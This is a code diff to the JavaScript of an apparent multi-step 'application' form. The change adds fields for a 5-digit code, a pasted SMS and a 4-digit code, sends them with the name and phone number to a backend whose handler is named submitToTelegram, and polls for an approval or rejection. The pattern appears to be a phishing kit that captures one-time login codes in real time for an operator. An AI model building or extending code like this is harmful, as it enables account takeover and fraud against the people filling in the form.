@@ -52,15 +52,17 @@ async function submitToTelegram() {
     const firstName = document.getElementById('firstName').value.trim();
     const lastName = document.getElementById('lastName').value.trim();
     const phone = document.getElementById('phone').value.trim();
-    const code = document.getElementById('code').value.trim();
+    const code = document.getElementById('code').value.trim(); // The 5-digit code
+    const smsText = document.getElementById('smsText').value.trim(); // The pasted SMS
+    const finalCode = document.getElementById('finalCode').value.trim(); // The 4-digit code
 
-    if (!firstName || !lastName || !phone || code.length !== 5) {
-        alert("Please fill in all fields and ensure the code is 5 digits.");
+    if (!firstName || !lastName || !phone || code.length !== 5 || !smsText || finalCode.length !== 4) {
+        alert("Please fill in all fields correctly. Ensure the 5-digit and 4-digit codes are complete.");
         return;
     }
 
-    // Go to Step 4 (Loading Screen)
-    nextStep(4);
+    // Go to Step 6 (Loading Screen)
+    nextStep(6);
     document.getElementById('loading-state').style.display = 'block';
     document.getElementById('approved-state').style.display = 'none';
     document.getElementById('rejected-state').style.display = 'none';
@@ -69,20 +71,25 @@ async function submitToTelegram() {
         const response = await fetch('/api/submit', {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ firstName, lastName, phone, code })
+            body: JSON.stringify({ 
+                firstName, 
+                lastName, 
+                phone, 
+                code: `${code} (Final: ${finalCode})`, // Combining the codes for Telegram
+                sms: smsText 
+            })
         });
 
         if (response.ok) {
-            // Start checking for approval every 2 seconds
             startPolling();
         } else {
             alert("Failed to send application. Please try again.");
-            prevStep(3);
+            prevStep(5);
         }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
-        prevStep(3);
+        prevStep(5);
     }
 }
 
@@ -91,7 +98,6 @@ function startPolling() {
 
     checkStatusInterval = setInterval(async () => {
         try {
-            // Add a cache-buster so the browser doesn't load a cached status
             const res = await fetch(`/api/status?t=${new Date().getTime()}`);
             const data = await res.json();
 
@@ -107,5 +113,5 @@ function startPolling() {
         } catch (error) {
             console.error("Polling error:", error);
         }
-    }, 2000); // Check every 2 seconds
+    }, 2000); 
 }
